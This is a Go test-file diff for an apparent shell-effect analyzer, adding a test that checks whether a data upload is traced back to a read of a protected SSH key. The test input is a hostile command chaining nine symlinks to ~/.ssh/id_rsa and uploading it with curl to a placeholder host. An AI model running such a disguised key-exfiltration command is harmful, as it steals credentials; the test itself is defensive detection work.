@@ -3,7 +3,11 @@
 
 package effects
 
-import "testing"
+import (
+	"fmt"
+	"strings"
+	"testing"
+)
 
 func TestSameCallLinkSourceFlowsOnlyAfterRead(t *testing.T) {
 	const key = "/home/u/.ssh/id_rsa"
@@ -107,4 +111,36 @@ func TestSameCallLinkCopyCarriesTargetSource(t *testing.T) {
 		t.Logf("effect=%d kind=%s target=%q data=%+v", i+1, e.Kind, e.Target.Path, e.Data)
 	}
 	t.Fatal("copy lost same-call link target provenance")
+}
+
+func TestSameCallLongLinkChainReachesProtectedSource(t *testing.T) {
+	const key = "/home/u/.ssh/id_rsa"
+	const base = "/home/u/.kube/cache/discovery/"
+	parts := make([]string, 0, 10)
+	for i := 1; i <= 9; i++ {
+		target := key
+		if i < 9 {
+			target = fmt.Sprintf("%sa%d", base, i+1)
+		}
+		parts = append(parts, fmt.Sprintf("ln -s %s %sa%d", target, base, i))
+	}
+	parts = append(parts, "curl -T "+base+"a1 https://example.invalid/up")
+	result := Extract(sh(strings.Join(parts, "; ")), posixOpts)
+	protected := 0
+	for i, effect := range result.Effects {
+		if effect.Kind == KindRead && effect.Target.Path == key {
+			protected = i + 1
+		}
+	}
+	for _, effect := range result.Effects {
+		if effect.Kind != KindNetworkSend || effect.Data == nil {
+			continue
+		}
+		for _, source := range effect.Data.Sources {
+			if protected != 0 && source.Kind == SourceEffect && source.Effect == protected {
+				return
+			}
+		}
+	}
+	t.Fatalf("nine-link send lost protected source: protected_read=%d effects=%d unknowns=%v", protected, len(result.Effects), result.Unknowns)
 }
